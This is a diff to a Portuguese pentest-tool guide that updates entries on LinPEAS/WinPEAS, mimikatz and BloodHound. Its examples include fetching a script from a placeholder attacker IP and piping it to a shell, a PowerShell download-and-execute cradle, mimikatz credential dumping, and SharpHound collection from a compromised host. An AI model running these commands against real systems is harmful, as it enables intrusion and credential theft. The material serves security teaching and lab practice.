@@ -14,7 +14,7 @@ Reúne ferramentas que mostram como permissões, configurações e credenciais p
 
 **Também úteis nesta categoria:** [NetExec](05-exploracao-servicos-bancos-dados.md#54-netexec-nxc), para avaliar credenciais e permissões em redes Windows e *Active Directory*.
 
-## 6.1 PEAS Suite (LinPEAS / WinPEAS) — build 2026-07-01 { #61-peas-suite-linpeas-winpeas }
+## 6.1 PEAS Suite (LinPEAS / WinPEAS) — build 2026-11-30 { #61-peas-suite-linpeas-winpeas }
 
 <span class="tool-tag">vulnerabilidades</span> <span class="tool-tag">windows</span> <span class="tool-tag">terminal</span>
 
@@ -31,9 +31,9 @@ Reúne ferramentas que mostram como permissões, configurações e credenciais p
 
 ??? info "Como funciona"
 
-    A PEAS Suite (*Privilege Escalation Awesome Scripts*) compreende dois *scripts* de enumeração massiva e automatizada — LinPEAS (Bash, para sistemas Unix-like) e WinPEAS (C#/.NET, para sistemas Windows) — projetados para varrer sistematicamente o sistema operacional comprometido em busca de vetores de escalonamento de privilégios.
+    A PEAS Suite (*Privilege Escalation Awesome Scripts*) reúne duas ferramentas de enumeração — LinPEAS (*shell script*, para sistemas Unix-like) e WinPEAS (C#/.NET, com versões em PowerShell e em lote, para Windows) — que procuram, no sistema em que são executadas, configurações que permitem escalonar privilégios.
 
-    Em baixo nível, os *scripts* não exploram vulnerabilidades diretamente; em vez disso, executam centenas de verificações determinísticas e heurísticas (leitura de permissões de arquivos SUID/SGID, análise de tarefas *cron*/*Scheduled Tasks*, enumeração de capacidades do *kernel*, busca por credenciais em arquivos de configuração e histórico de *shell*, verificação de *binários* com permissões de execução elevadas) e correlacionam os achados com bancos de dados conhecidos de técnicas de escalonamento (como o GTFOBins), destacando os resultados via codificação de cores baseada em probabilidade de exploração (vermelho para altíssima probabilidade).
+    Em baixo nível, os *scripts* não exploram vulnerabilidades diretamente; em vez disso, executam centenas de verificações determinísticas e heurísticas (leitura de permissões de arquivos SUID/SGID, análise de tarefas *cron*/*Scheduled Tasks*, enumeração de capacidades do *kernel*, busca por credenciais em arquivos de configuração e histórico de *shell*, verificação de *binários* com permissões de execução elevadas) e correlacionam os achados com bancos de dados conhecidos de técnicas de escalonamento (como o GTFOBins), destacando os resultados por cores (vermelho sobre amarelo para os achados mais prováveis e vermelho para configurações suspeitas).
 
 **Principais Funcionalidades:**
 
@@ -60,7 +60,7 @@ python3 -m http.server 8080
 # Download e execução direta em memória no alvo comprometido (Linux), sem gravação em disco
 curl -s [http://IP_atacante:8080/linpeas.sh] | sh
 
-# Execução com saída completa redirecionada para arquivo, ignorando etapas demoradas de verificação de CVEs
+# Execução de todas as verificações, com saída em arquivo (-a é mais demorado e ruidoso: também testa senhas comuns nas contas locais)
 ./linpeas.sh -a > [saida_linpeas.txt]
 ```
 
@@ -74,7 +74,7 @@ powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://[IP_atacante
 **Situação:** Revisar a configuração de uma máquina Linux do seu laboratório.
 
 ```bash
-./linpeas.sh -a > saida_linpeas.txt
+./linpeas.sh > saida_linpeas.txt
 ```
 
 **O que observar:** As seções do relatório e as cores: os itens em destaque são os primeiros a revisar e corrigir.
@@ -120,7 +120,7 @@ powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://[IP_atacante
 
 ```powershell
 # Inicialização da ferramenta (requer execução em contexto administrativo local no Windows)
-mimikatz.exe
+.\mimikatz.exe
 ```
 
 ```text title="Console do mimikatz"
@@ -148,7 +148,7 @@ sekurlsa::logonpasswords
 
 **O que observar:** As sessões abertas e os dados guardados de cada conta; com proteções ativas, como o *Credential Guard*, parte deles deixa de aparecer.
 
-## 6.3 BloodHound — v9.4.0 { #63-bloodhound }
+## 6.3 BloodHound — v9.10.1 { #63-bloodhound }
 
 <span class="tool-tag">active-directory</span> <span class="tool-tag">windows</span> <span class="tool-tag">interface-gráfica</span>
 
@@ -198,9 +198,9 @@ sekurlsa::logonpasswords
 
 ??? info "Como funciona"
 
-    O BloodHound é uma ferramenta de análise de grafos para ambientes *Active Directory* e Azure AD, composta por um coletor de dados (*Ingestor*, tradicionalmente o SharpHound) e uma interface de visualização baseada no banco de dados orientado a grafos Neo4j.
+    O BloodHound é uma ferramenta de análise de grafos para ambientes *Active Directory* e Entra ID (antigo Azure AD), composta por um coletor de dados (como o SharpHound) e uma aplicação web que usa o PostgreSQL e o banco de grafos Neo4j.
 
-    Em baixo nível, o coletor enumera exaustivamente o domínio através de consultas LDAP e chamadas de API do Windows (ex: enumeração de sessões via NetSessionEnum, permissões de ACLs via consultas ao *Security Descriptor* de objetos), mapeando relações de confiança complexas — como pertencimento a grupos, permissões delegadas, sessões de logon ativas e privilégios de acesso remoto — que são normalmente invisíveis a uma análise manual.
+    Em baixo nível, o coletor enumera o domínio através de consultas LDAP e chamadas de API do Windows (ex: enumeração de sessões via NetSessionEnum, permissões de ACLs via consultas ao *Security Descriptor* de objetos), mapeando relações de confiança complexas — como pertencimento a grupos, permissões delegadas, sessões de logon ativas e privilégios de acesso remoto — que são normalmente invisíveis a uma análise manual.
 
     A plataforma então aplica a teoria dos grafos para calcular algoritmicamente o *caminho de menor resistência* (*shortest path*) entre um usuário de baixo privilégio comprometido e o objetivo final (tipicamente, o grupo *Domain Admins*), revelando cadeias de ataque não intencionais decorrentes do acúmulo orgânico de permissões ao longo do tempo.
 
@@ -232,7 +232,7 @@ sudo bloodhound-stop
 
 ```powershell
 # Coleta de dados no domínio a partir de uma máquina Windows já comprometida (executando o SharpHound.exe)
-SharpHound.exe -c All
+.\SharpHound.exe -c All
 ```
 
 ```bash
